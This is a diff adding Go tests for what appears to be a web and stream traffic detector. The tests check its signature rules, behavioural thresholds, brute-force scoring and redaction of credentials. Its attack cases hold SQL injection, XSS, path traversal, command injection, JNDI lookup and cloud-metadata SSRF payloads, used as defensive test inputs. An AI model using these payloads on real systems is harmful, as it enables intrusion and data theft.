@@ -1,0 +1,187 @@
+package inspect
+
+import (
+	"fmt"
+	"strings"
+	"testing"
+	"time"
+)
+
+var t0 = time.Date(2026, 12, 23, 10, 0, 0, 0, time.UTC)
+
+func request(mod func(*Event)) *Event {
+	ev := &Event{
+		Kind: KindHTTP, Time: t0, RemoteAddr: "203.0.113.9", Host: "example.com",
+		Method: "GET", URI: "/", Status: 200, UserAgent: "Mozilla/5.0",
+		RequestHeaders: map[string]string{"accept": "text/html"},
+	}
+	if mod != nil {
+		mod(ev)
+	}
+	return ev
+}
+
+func rules(findings []Finding) string {
+	var ids []string
+	for _, f := range findings {
+		ids = append(ids, f.Rule)
+	}
+	return strings.Join(ids, ",")
+}
+
+func TestSignaturesMatchAttacks(t *testing.T) {
+	cases := []struct {
+		rule string
+		mod  func(*Event)
+	}{
+		{"sqli", func(e *Event) { e.Query = "id=1%27%20UNION%20SELECT%20password%20FROM%20users--" }},
+		{"sqli", func(e *Event) { e.Query = "id=1'+or+'1'='1" }},
+		{"sqli", func(e *Event) { e.Body = `q=1 AND SLEEP(5)` }},
+		{"xss", func(e *Event) { e.Query = "q=%3Cscript%3Ealert(1)%3C/script%3E" }},
+		{"xss", func(e *Event) { e.Query = "q=%253Csvg%2520onload%253Dalert(1)%253E" }},
+		{"path_traversal", func(e *Event) { e.URI = "/static/../../etc/passwd" }},
+		{"path_traversal", func(e *Event) { e.Query = "file=..%2f..%2fetc%2fpasswd" }},
+		{"command_injection", func(e *Event) { e.Query = "host=1.1.1.1;cat /etc/hosts" }},
+		{"jndi", func(e *Event) { e.UserAgent = "${jndi:ldap://evil/a}" }},
+		{"jndi", func(e *Event) { e.RequestHeaders["x-api-version"] = "${${lower:j}ndi:rmi://x}" }},
+		{"ssrf", func(e *Event) { e.Query = "url=http://169.254.169.254/latest/meta-data" }},
+		{"sensitive_file", func(e *Event) { e.URI = "/.env" }},
+		{"sensitive_file", func(e *Event) { e.URI = "/app/.git/config" }},
+		{"admin_probe", func(e *Event) { e.URI = "/wp-login.php" }},
+		{"scanner_ua", func(e *Event) { e.UserAgent = "sqlmap/1.7" }},
+		{"unusual_method", func(e *Event) { e.Method = "PROPFIND" }},
+		{"missing_user_agent", func(e *Event) { e.UserAgent = "" }},
+	}
+	d := NewDetector(0)
+	for _, c := range cases {
+		ev := request(c.mod)
+		got := d.Inspect(ev).Findings
+		if !strings.Contains(","+rules(got)+",", ","+c.rule+",") {
+			t.Errorf("%s not found for %+v, got %q", c.rule, ev, rules(got))
+		}
+	}
+}
+
+func TestSignaturesIgnoreOrdinaryTraffic(t *testing.T) {
+	d := NewDetector(0)
+	for _, mod := range []func(*Event){
+		func(e *Event) { e.URI = "/blog/select-from-the-menu"; e.Query = "page=2&sort=desc" },
+		func(e *Event) { e.URI = "/api/users/42"; e.Method = "DELETE" },
+		func(e *Event) { e.Query = "q=union+station+to+airport" },
+		func(e *Event) { e.Query = "redirect=https://example.com/home" },
+		func(e *Event) { e.URI = "/assets/app.min.js"; e.Referer = "https://example.com/?a=1" },
+		func(e *Event) { e.Body = `{"name":"O'Brien","note":"and 1 more"}` },
+		func(e *Event) { e.RequestHeaders["cookie"] = "session=YWJjZA==; lang=en" },
+	} {
+		if got := d.Inspect(request(mod)).Findings; len(got) != 0 {
+			t.Errorf("false positive %q for %+v", rules(got), request(mod))
+		}
+	}
+}
+
+func TestEvidenceNeverHoldsCredentials(t *testing.T) {
+	d := NewDetector(0)
+	got := d.Inspect(request(func(e *Event) { e.Query = "password=x'+or+'1'='1" })).Findings
+	if len(got) == 0 || got[0].Rule != "sqli" {
+		t.Fatalf("findings = %+v", got)
+	}
+	if got[0].Evidence != "" {
+		t.Fatalf("evidence of a password parameter: %q", got[0].Evidence)
+	}
+	got = d.Inspect(request(func(e *Event) { e.Query = "id=1+union+select+1" })).Findings
+	if got[0].Evidence == "" {
+		t.Fatal("other parameters keep an excerpt")
+	}
+}
+
+func TestBehaviourFiresOncePerMinute(t *testing.T) {
+	d := NewDetector(0)
+	count := map[string]int{}
+	for i := range Thresholds.NotFound * 3 {
+		res := d.Inspect(request(func(e *Event) {
+			e.URI = fmt.Sprintf("/missing/%d", i)
+			e.Status = 404
+		}))
+		for _, f := range res.Findings {
+			count[f.Rule]++
+		}
+	}
+	if count["path_scan"] != 1 {
+		t.Fatalf("path_scan fired %d times in one minute", count["path_scan"])
+	}
+	res := d.Inspect(request(func(e *Event) { e.Time = t0.Add(time.Minute); e.Status = 404 }))
+	if len(res.Findings) != 0 {
+		t.Fatal("a new minute starts from zero")
+	}
+}
+
+func TestBruteForceAndScore(t *testing.T) {
+	d := NewDetector(0)
+	var res Result
+	for range Thresholds.AuthFailures {
+		res = d.Inspect(request(func(e *Event) { e.Method = "POST"; e.URI = "/login"; e.Status = 401 }))
+	}
+	if rules(res.Findings) != "brute_force" || res.Score != SeverityHigh.Weight() {
+		t.Fatalf("findings = %q score = %v", rules(res.Findings), res.Score)
+	}
+	p, ok := d.Client("203.0.113.9", t0.Add(scoreHalfLife))
+	if !ok || p.Score < 4.99 || p.Score > 5.01 {
+		t.Fatalf("the score halves after an hour, got %+v", p)
+	}
+	if p.Requests != int64(Thresholds.AuthFailures) || p.Findings != 1 {
+		t.Fatalf("profile = %+v", p)
+	}
+}
+
+func TestStreamBehaviour(t *testing.T) {
+	d := NewDetector(0)
+	fired := map[string]bool{}
+	for i := range Thresholds.EmptySessions {
+		res := d.Inspect(&Event{Kind: KindStream, Time: t0, RemoteAddr: "198.51.100.2", RemotePort: 40000 + i, Status: 200})
+		for _, f := range res.Findings {
+			fired[f.Rule] = true
+		}
+	}
+	if !fired["port_probe"] {
+		t.Fatal("empty sessions are probing")
+	}
+}
+
+func TestServerErrorsAreAboutTheHost(t *testing.T) {
+	d := NewDetector(0)
+	fired := false
+	for i := range Thresholds.ServerErrors {
+		res := d.Inspect(request(func(e *Event) {
+			e.RemoteAddr = fmt.Sprintf("192.0.2.%d", i)
+			e.Status = 502
+		}))
+		for _, f := range res.Findings {
+			if f.Rule == "server_errors" {
+				fired = true
+				if res.Score != 0 {
+					t.Fatal("a failing upstream must not raise the score of a client")
+				}
+			}
+		}
+	}
+	if !fired {
+		t.Fatal("a burst of 5xx is reported")
+	}
+}
+
+func TestClientsAreBounded(t *testing.T) {
+	d := NewDetector(3)
+	for i := range 5 {
+		d.Inspect(request(func(e *Event) {
+			e.RemoteAddr = fmt.Sprintf("192.0.2.%d", i)
+			e.Time = t0.Add(time.Duration(i) * time.Second)
+		}))
+	}
+	top := d.TopClients(0, t0)
+	if len(top) != 3 || top[0].Addr != "192.0.2.4" {
+		t.Fatalf("clients = %+v", top)
+	}
+	if _, ok := d.Client("192.0.2.0", t0); ok {
+		t.Fatal("the least recently seen client is dropped")
+	}
+}
